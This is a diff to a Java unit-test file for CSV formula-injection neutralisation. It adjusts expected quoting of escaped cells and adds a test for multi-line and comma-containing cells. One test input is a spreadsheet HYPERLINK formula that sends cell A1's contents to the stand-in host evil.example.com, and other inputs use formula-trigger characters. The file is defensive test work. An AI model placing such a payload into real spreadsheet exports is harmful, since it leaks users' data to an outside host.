@@ -47,7 +47,7 @@ public class CsvFormulaInjectionTest {
     @Test
     public void aHyperlinkExfiltrationPayloadIsNeutralised() throws Exception {
 
-        assertEquals("'=HYPERLINK(\"http://evil.example.com?d=\"&A1,\"click\")\n",
+        assertEquals("\"'=HYPERLINK(\"\"http://evil.example.com?d=\"\"&A1,\"\"click\"\")\"\n",
                 write(true, "=HYPERLINK(\"http://evil.example.com?d=\"&A1,\"click\")"));
     }
 
@@ -58,7 +58,7 @@ public class CsvFormulaInjectionTest {
         assertEquals("'+a\n", write(true, "+a"));
         assertEquals("'@a\n", write(true, "@a"));
         assertEquals("'\ta\n", write(true, "\ta"));
-        assertEquals("'\ra\n", write(true, "\ra"));
+        assertEquals("\"'\ra\"\n", write(true, "\ra"));
     }
 
     /** A minus that starts an expression rather than a number still has to be caught. */
@@ -106,6 +106,13 @@ public class CsvFormulaInjectionTest {
         assertEquals("=1+1\n", write(false, "=1+1"));
         assertEquals("-1+1\n", write(false, "-1+1"));
         assertEquals("@a\n", write(false, "@a"));
+    }
+
+    @Test
+    public void preservesLogicalCellsInSpreadsheetExports() throws Exception {
+        assertEquals("name,\"line one\r\nline two\",\"a,b\",\"a\"\"b\",'  =1\n",
+                write(true, "name", "line one\r\nline two", "a,b", "a\"b", "  =1"));
+        assertEquals("a,b\nc\n", write(false, "a,b\nc"));
     }
 
     /** And the default constructor must stay the unneutralised one. */
